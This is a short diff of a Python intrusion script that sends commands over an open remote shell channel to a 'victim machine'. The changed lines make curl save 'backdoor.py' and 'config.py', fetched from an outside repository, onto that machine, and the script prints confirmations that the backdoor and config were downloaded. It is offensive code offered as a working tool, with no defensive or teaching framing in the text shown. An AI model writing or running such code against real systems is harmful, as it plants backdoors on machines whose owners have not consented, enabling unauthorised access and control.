@@ -35,20 +35,16 @@ try:
     shell_channel.send(b"cd ../../bin\n")
     time.sleep(2)
 
-    shell_channel.send("pwd\n")
-    time.sleep(2)
-    output = shell_channel.recv(4096).decode()
-    print(output)
 
     # get backdoor
     backdoor_link = f"{repo_path}/main/backdoor.py\n"
-    shell_channel.send((f"curl {backdoor_link}").encode())
+    shell_channel.send((f"curl -o backdoor.py {backdoor_link}").encode())
     time.sleep(1)
     print("Backdoor has been downloaded to victim machine")
 
     # get config
     config_link = f"{repo_path}/main/config.py\n"
-    shell_channel.send((f"curl {config_link}").encode())
+    shell_channel.send((f"curl -O {config_link}").encode())
     time.sleep(1)
     print("Config has been downloaded to victim machine")
 
